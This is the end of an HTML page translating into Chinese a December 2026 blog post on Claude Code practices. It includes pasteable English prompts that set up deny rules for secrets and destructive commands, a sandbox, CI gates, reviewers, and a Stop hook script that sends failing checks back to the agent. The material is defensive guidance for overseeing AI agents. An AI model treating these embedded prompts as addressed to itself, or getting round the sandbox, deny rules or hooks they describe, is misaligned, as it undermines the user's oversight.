+<div class="ch"><span>提示詞<span class="lang">PROMPT</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code>Here's what needs to happen:
+1. [Task and why]. It's done when [check].
+2. [Task and why]. It's done when [check]. It needs the first one, so wait until that's merged.
+Propose the threads and wait for my go-ahead. Run three at a time at most, and not two that touch the same files. If one reports back without the output of the check, send it back.</code></pre>
+</div>
+<p><strong>小知識</strong></p>
+<ul>
+<li>你可以分別設定模型，主要工作階段用一個模型，執行緒用另一個模型。在預設情況下，執行緒會在 Opus 上執行，所以可能很快就用掉你的方案用量。</li>
+<li>雲端執行緒可以使用你帳號上的所有連接器，所以連接新東西時請留意這一點。</li>
+<li>如果執行緒要求權限，它會一直等到你回覆。你隨時可以在該執行緒裡回覆。</li>
+<li>如果你希望自己的規則和 hook 生效，也可以<a href="https://code.claude.com/docs/en/claude-projects#run-a-thread-on-your-own-computer">在自己的電腦上執行執行緒</a>。</li>
+<li>執行緒數量沒有設定可以調整，所以那個三個的上限其實只是一個請求。</li>
+</ul>
+<h2 id="give-claude-a-bigger-task">交給 Claude 更大的任務</h2>
+<p>如果回頭看看那些舊的最佳實務，它們其實都還在，只是換了位置：</p>
+<div class="art-table"><table><thead><tr><th>我們以前做的事</th><th>現在由誰來做</th></tr></thead><tbody><tr><td data-label="我們以前做的事">引導</td><td data-label="現在由誰來做">模型</td></tr><tr><td data-label="我們以前做的事">核准</td><td data-label="現在由誰來做">自動模式</td></tr><tr><td data-label="我們以前做的事">說不</td><td data-label="現在由誰來做">你的拒絕規則和環境</td></tr><tr><td data-label="我們以前做的事">檢查</td><td data-label="現在由誰來做">你的測試、你的 hook、CI 和一個全新的審查者</td></tr><tr><td data-label="我們以前做的事">啟動工作階段</td><td data-label="現在由誰來做">你，或一個主要工作階段</td></tr></tbody></table></div>
+<p>所以以前我們自己做的幾乎每一件事，現在都交給了模型、執行框架或環境。我們仍然在場，負責啟動第一個工作階段，並審查產出的結果。</p>
+<p>既然模型已經很擅長獨立工作好幾個小時，就交給 Claude 大任務，讓它放手去做。請確保你已經把檢查和 CI 設定成在它們通過之前，任何東西都不會被合併，也把環境設定成 Claude 只能接觸到任務所需的東西。然後看看你的工作階段還會在哪裡卡住或需要你，那就是下一個可以交出去的地方。</p>
+<p><strong>試試看：</strong> 為了讓你輕鬆上手，你可以在自己的機器上，從 repo 的根目錄把這段提示詞貼進 Claude Code。它會檢查你已經有什麼、協助你設定缺少的部分，並在過程中問你一些問題，所以這一次請留在旁邊。</p>
+<div class="art-code art-prompt">
+<div class="ch"><span>提示詞<span class="lang">PROMPT</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code># Set up this repo for long-running sessions
+
+I want to hand you a big task in a cloud session, leave it running, and trust the PR that comes back. We're done when the gaps I agree to fix are committed on a new branch, you've shown me the checks working, and I have a list of what's left for me to do.
+
+## What a good setup looks like
+
+Translate this to my stack. Claude Code changes fast, so check each setting against my version and the Claude Code docs. If they disagree with this list, go with the docs and tell me.
+
+1. **Instructions.** CLAUDE.md only has what you can't see from the code, plus the command to run the tests. No folder tours, no all caps, and every rule says why. A rule that can't be broken becomes a deny rule, a hook or a CI check.
+2. **Auto mode.** Old allow rules skip the classifier, so the ones I don't need should go. The repos and hosts I trust go in `autoMode.environment` in ~/.claude/settings.json, with "$defaults" kept in. It isn't read from the repo, and it doesn't come along to the cloud.
+3. **Deny rules** in .claude/settings.json for what can't be undone: a Read rule for every ignored file with a secret, and Bash rules for commands that throw away uncommitted work, merge, publish, deploy or delete data. Keys in my home folder get a Read rule in my own settings. Bash rules only match the text of a command.
+4. **Sandbox** in my own settings: `sandbox.enabled` and `failIfUnavailable` true, `allowUnsandboxedCommands` and `autoAllowBashIfSandboxed` false, and a deny entry in `sandbox.credentials.envVars` for every token in my shell. Tests need their own env file with fake values first. The test runner never goes in `excludedCommands`. Skip this on native Windows.
+5. **Cloud environment.** Limited network access with only the domains we need, a setup script under five minutes, test values as environment variables, and real keys only as network secrets with the smallest scope.
+6. **Checks.** Acceptance tests for the first task that I review before any code changes, a skill at .claude/skills/verify/SKILL.md for really running the project, and a scripts/check.sh that works on Ubuntu from a fresh clone, starts its own services, stays fast, and exits with an error if anything fails.
+7. **Stop hook.** A command hook on Stop in .claude/settings.json, with `"command": "bash"` and `"args": ["${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh"]`, and the script at the end of this prompt copied as is. Edit deny rules protect the hook folder, the settings files, check.sh and the acceptance tests.
+8. **CI.** It runs check.sh on every PR, plus whatever is too slow for the hook. CODEOWNERS lists every file that decides what passes, and the risky paths. The default branch requires a PR, the CI job by name, a code owner review (unless I work alone), resolved conversations and an up-to-date branch, also for admins. Deploy keys live in a GitHub environment that only the default branch can use.
+9. **Review.** A Claude reviewer on PRs, and a short REVIEW.md that says what failure means here, asks for a file and line as evidence, skips what CI already checks, and caps nits at five. On Team or Enterprise the reviewer can be Claude Ship, with Approvals in observe mode first, its policy file in CODEOWNERS, and a rule that names Code Review.
+10. **Projects.** Cloud threads don't load the repo's deny rules or hooks, so project instructions say what done means and what's off limits, and CI has to catch the rest.
+
+## How to work
+
+**Look first.** Check my Claude Code version, CLAUDE.md files, rules, skills, hooks, .claude/settings.json, how tests and CI run, CODEOWNERS, and the rules on my default branch (use gh, read-only). Some files can have secrets in them, and I don't want those in this transcript. So leave ~/.claude.json and my .env files closed, and for ~/.claude/settings.json and .claude/settings.local.json use jq to list the keys and count the rules. Give me one short table with what I have, what's missing and what doesn't apply for each of the ten points, and tell me which three gaps are the riskiest and why.
+
+**Ask what you can't find,** one question at a time and with your best guess: which plan I'm on, what can't be undone here, which paths are risky, who reviews, if a merge or a comment can start a deploy, and which task I want to hand over first and what done means for it. Then propose what to fix and what to skip. A small setup I understand is better than a complete one.
+
+**Fix it on a new branch,** the riskiest first, after checking that I have no uncommitted changes. For each change, tell me in two sentences what it protects me from, show me the diff, and commit it once I say yes. Add the deny rules last, in one edit, because they apply right away and block your own edits. Leave pushing, GitHub settings and my own settings files to me, and give me the snippet or the steps instead. If something gets blocked, tell me what to do instead of working around it.
+
+**Show me that it works** in a fresh clone in a temp folder, so none of my ignored files are in there. Run on-stop.sh yourself with CLAUDE_CODE_REMOTE=true and CLAUDE_PROJECT_DIR set to that clone: once as is, and once with a test you broke on purpose. Show me the output and the exit codes, which should be 0 and then 2, and remove /tmp/check.tries after. Only use fake secrets, and nothing that really publishes, pushes or deploys. If I'm not on Ubuntu, give me a prompt to test this in a cloud session instead.
+
+**End with what I need next:** the commands I should run myself (like /doctor prompt-audit, /permissions, /auto-mode-setup and /install-github-app), what to set in GitHub and on claude.ai, the values for my cloud environment, a prompt.txt for my first task, and project instructions if I have Projects. And tell me what you couldn't check.
+
+## The hook script
+
+~~~bash
+#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# Only do this in a cloud session
+[ "$CLAUDE_CODE_REMOTE" = "true" ] || exit 0
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# Your checks pass, so Claude can stop
+if bash scripts/check.sh &gt; /tmp/check.log 2&gt;&amp;1 &lt; /dev/null; then
+  rm -f /tmp/check.tries; exit 0
+fi
+
+# Still failing after three tries, so let Claude stop
+echo try &gt;&gt; /tmp/check.tries
+if [ "$(wc -l &lt; /tmp/check.tries)" -gt 3 ]; then
+  rm -f /tmp/check.tries
+  echo '{"systemMessage": "scripts/check.sh is still failing after three tries"}'
+  exit 0
+fi
+
+# Show Claude what failed, and send it back
+echo "scripts/check.sh failed:" &gt;&amp;2
+tail -n 80 /tmp/check.log | tail -c 8000 &gt;&amp;2
+echo "If a check is wrong or you can't reach something, don't work around it. Say what's blocking you." &gt;&amp;2
+echo "Checks failed"
+exit 2
+~~~</code></pre>
+</div>
+<p>你也可以看看<a href="https://code.claude.com/docs/en/best-practices">文件中的最佳實務</a>，或觀看<a href="https://youtu.be/vlfCjWuv4es">我的演講</a>談這個主題。</p>
+</div>
+</div>
+</div>
+<footer class="foot"><div class="wrap"><div class="in">原文作者：Lydia Hallie｜發布日期：2026 年 12 月 16 日｜<a href="https://claude.dev/blog/rethinking-claude-code-best-practices/">英文原文連結</a><br>本頁為完整繁體中文翻譯。內容為原作者觀點，未經查證。</div></div></footer>
+<script>
+(function(){
+  var reduce = window.matchMedia && window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+  document.querySelectorAll('.art-fig').forEach(function(fig){
+    var box = fig.querySelector('.art-anim-box');
+    var v = fig.querySelector('video');
+    var btn = fig.querySelector('.anim-toggle');
+    function setState(playing){ box.classList.toggle('playing', playing); btn.textContent = playing ? '暫停動畫' : '播放動畫'; btn.setAttribute('aria-pressed', playing ? 'true' : 'false'); }
+    function play(){ var p = v.play(); if (p && p.catch) p.catch(function(){ setState(false); }); setState(true); }
+    btn.addEventListener('click', function(){ if (v.paused) play(); else { v.pause(); setState(false); } });
+    if (!reduce && 'IntersectionObserver' in window) {
+      var io = new IntersectionObserver(function(es){ es.forEach(function(e){ if (e.isIntersecting) { if (!v.dataset.userPaused) play(); } else if (!v.paused) { v.pause(); setState(false); } }); }, {threshold:0.35});
+      io.observe(fig);
+      btn.addEventListener('click', function(){ v.dataset.userPaused = v.paused ? '1' : ''; });
+    }
+  });
+  document.querySelectorAll('.copy-btn').forEach(function(b){
+    b.addEventListener('click', function(){
+      var pre = b.closest('.art-code').querySelector('pre');
+      var text = pre.innerText;
+      function done(){ b.textContent='已複製'; setTimeout(function(){ b.textContent='複製'; },1600); }
+      if (navigator.clipboard && navigator.clipboard.writeText) { navigator.clipboard.writeText(text).then(done, fallback); } else fallback();
+      function fallback(){ var ta=document.createElement('textarea'); ta.value=text; document.body.appendChild(ta); ta.select(); try{document.execCommand('copy'); done();}catch(e){} document.body.removeChild(ta); }
+    });
+  });
+  var links = Array.prototype.slice.call(document.querySelectorAll('#tree a'));
+  var heads = links.map(function(a){ return document.getElementById(a.getAttribute('href').slice(1)); });
+  function spy(){ var cur=-1; heads.forEach(function(h,i){ if (h && h.getBoundingClientRect().top < 160) cur=i; }); links.forEach(function(a,i){ a.classList.toggle('on', i===cur); }); }
+  window.addEventListener('scroll', spy, {passive:true}); spy();
+})();
+</script>
+</body>
+</html>
